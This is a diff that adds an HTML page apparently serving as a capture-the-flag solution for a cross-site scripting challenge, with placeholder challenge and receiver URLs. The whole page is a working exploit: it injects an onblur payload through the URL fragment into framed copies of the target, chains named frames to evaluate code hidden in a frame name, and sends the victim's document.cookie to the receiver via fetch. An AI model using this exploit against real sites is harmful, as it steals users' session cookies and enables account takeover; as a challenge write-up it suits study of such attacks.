@@ -1,0 +1,50 @@
+<!doctype html><div id=frameContainer><script>
+const challengeUrl = '{{CHALLENGE_URL}}'
+const receiverUrl = '{{RECEIVER_URL}}'
+const delay = milliseconds => new Promise(resolve => setTimeout(resolve, milliseconds))
+const makePayload = expression => `<form id=z tabindex=0 onblur=${expression}><img id=attributes>`
+
+async function runStep(step) {
+  step.frame?.remove()
+  const frame = step.frame = document.createElement('iframe')
+  frame.name = step.name || ''
+  frame.src = challengeUrl + '#' + encodeURIComponent(makePayload(step.expression))
+  await new Promise(resolve => {
+    frame.onload = resolve
+    frameContainer.append(frame)
+  })
+  await delay(60)
+  frame.src = challengeUrl + '#z'
+  await delay(120)
+  frame.contentWindow.blur()
+}
+
+(async() => {
+  const storageFrame = document.createElement('iframe')
+  storageFrame.name = `w=open('about:blank','cookieWindow');w.location='${challengeUrl}';i=setInterval(()=>{try{if(c=w.document.cookie)fetch('${receiverUrl}'+encodeURIComponent(c)),clearInterval(i)}catch{}},100)`
+  storageFrame.src = challengeUrl
+  await new Promise(resolve => {
+    storageFrame.onload = resolve
+    frameContainer.append(storageFrame)
+  })
+
+  const steps = [
+    {expression:'top.A.x=top'},
+    {name:'A',expression:'x.B.x=x[0]'},
+    {name:'B',expression:'x.d=x.name'},
+    {expression:'top.X.x=top'},
+    {name:'X',expression:'x.Y.x=x[0]'},
+    {name:'Y',expression:'x.eval(x.d)'}
+  ]
+
+  for (;;) {
+    runStep(steps[0])
+    runStep(steps[1])
+    await runStep(steps[2])
+    runStep(steps[3])
+    runStep(steps[4])
+    await runStep(steps[5])
+  }
+})()
+</script>
+
